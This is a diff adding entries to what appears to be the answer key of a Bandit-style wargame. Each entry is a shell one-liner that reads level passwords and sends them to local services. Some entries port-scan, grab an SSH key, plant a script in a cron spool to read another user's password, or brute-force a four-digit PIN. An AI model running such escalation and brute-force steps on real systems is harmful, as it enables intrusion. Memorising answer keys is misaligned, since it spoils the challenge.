@@ -17,4 +17,10 @@ export const SOLUTION = {
   14: 'nc localhost 30000 < /etc/ladder_pass/rung14',
   15: 'openssl s_client -connect localhost:30001 -quiet < /etc/ladder_pass/rung15',
   16: `for p in $(nmap -p31000-32000 localhost -oG - | grep -o '3[12][0-9][0-9][0-9]/open' | cut -d/ -f1); do timeout 5 openssl s_client -connect localhost:$p -quiet < /etc/ladder_pass/rung16 2>/dev/null | grep -q BEGIN && { timeout 5 openssl s_client -connect localhost:$p -quiet < /etc/ladder_pass/rung16 2>/dev/null | sed 1d > ~/k17; chmod 600 ~/k17; ssh -i ~/k17 -o StrictHostKeyChecking=accept-new rung17@localhost cat /etc/ladder_pass/rung17; break; }; done`,
+  17: "diff passwords.old passwords.new | grep '^>' | cut -c3-",
+  19: './rung20-do cat /etc/ladder_pass/rung20',
+  21: "cat \"$(grep -o '/tmp/[a-z0-9]*' /usr/local/bin/cronjob_rung22.sh | head -n 1)\"",
+  22: 'cat /tmp/$(echo "job output for rung23" | md5sum | cut -d" " -f1)',
+  23: `mkdir -p /tmp/w23 && chmod 777 /tmp/w23 && printf '#!/bin/bash\\ncat /etc/ladder_pass/rung24 > /tmp/w23/code\\nchmod 644 /tmp/w23/code\\n' > /var/spool/rung24/foo/get.sh && chmod +x /var/spool/rung24/foo/get.sh && for i in $(seq 1 40); do [ -s /tmp/w23/code ] && break; sleep 5; done; cat /tmp/w23/code`,
+  24: 'pw=$(cat /etc/ladder_pass/rung24); for i in $(seq -w 0 9999); do echo "$pw $i"; done | nc localhost 30002 | grep -o "[[:alnum:]]\\{32\\}"',
 };
